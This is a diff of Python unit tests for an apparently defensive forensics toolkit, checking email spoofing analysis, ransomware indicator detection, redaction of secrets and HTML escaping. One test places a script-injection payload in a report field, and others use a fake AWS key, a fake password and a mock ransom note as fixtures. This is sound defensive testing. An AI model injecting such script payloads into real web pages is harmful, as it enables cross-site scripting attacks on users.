+            res = ff.f5d.analyze_email_forensics(str(eml), out_dir=td, log_fn=lambda *_: None)
+            self.assertEqual(res["emails_parsed"], 1)
+            rec = res["records"][0]
+            self.assertTrue(rec["reply_to_mismatch"])
+            self.assertEqual(rec["spf"], "fail")
+            self.assertEqual(rec["dmarc"], "fail")
+            self.assertEqual(rec["relay_hops"], 1)
+
+    def test_ransomware_detector_flags_notes_ext_and_entropy(self):
+        with tempfile.TemporaryDirectory() as td:
+            (Path(td) / "README_DECRYPT.txt").write_text("Your files are encrypted", encoding="utf-8")
+            (Path(td) / "db.sql.lockbit").write_bytes(_os.urandom(1024))
+            res = ff.f5d.detect_ransomware_indicators(td, out_dir=td, log_fn=lambda *_: None)
+            self.assertEqual(res["verdict"], "critical")
+            self.assertEqual(len(res["ransom_notes"]), 1)
+            self.assertEqual(res["suspicious_extensions"].get(".lockbit"), 1)
+            self.assertGreaterEqual(len(res["high_entropy_files"]), 1)
+
+    def test_cloud_container_audit_redacts_secrets(self):
+        with tempfile.TemporaryDirectory() as td:
+            fake_aws = "AKIA" + "1234567890ABCDEF"
+            fake_env = Path(td) / ".env"
+            fake_env.write_text(f"AWS_ACCESS_KEY_ID={fake_aws}\nDB_PASSWORD=SuperSecretPass9876!\n", encoding="utf-8")
+            res = ff.f5c.audit_cloud_and_containers(td, out_dir=td, log_fn=lambda *_: None)
+            self.assertEqual(res["secret_exposures"], 2)
+            raw_rep = (Path(td) / "Cloud Container Audit Report.json").read_text(encoding="utf-8")
+            self.assertNotIn(fake_aws, raw_rep)
+            self.assertNotIn("SuperSecretPass9876!", raw_rep)
+            self.assertIn("<REDACTED sha256:", raw_rep)
+
+    def test_unified_case_dashboard_html_and_xss_escape(self):
+        with tempfile.TemporaryDirectory() as td:
+            (Path(td) / "Ransomware Triage Report.json").write_text(
+                json.dumps({"verdict": "<script>alert(1)</script>", "risk_score": 80}), encoding="utf-8"
+            )
+            d = ff.f5r.build_unified_case_dashboard(td, log_fn=lambda *_: None)
+            self.assertEqual(d["reports_loaded"], 1)
+            html_out = Path(d["path"]).read_text(encoding="utf-8")
+            self.assertNotIn("<script>alert(1)</script>", html_out)
+            self.assertIn("&lt;script&gt;alert(1)&lt;/script&gt;", html_out)
+
+    def test_web_ui_exposes_v5_controls(self):
+        for btn in ("sigma", "stix", "seal", "vdisk", "pcap", "usn", "triage", "yara-gen", "wal", "browser-audit", "recycle", "linux-audit", "doc-triage", "email", "ransom", "cloud-audit", "dashboard"):
+            self.assertIn(f"start('{btn}')", ff.WEB_HTML)
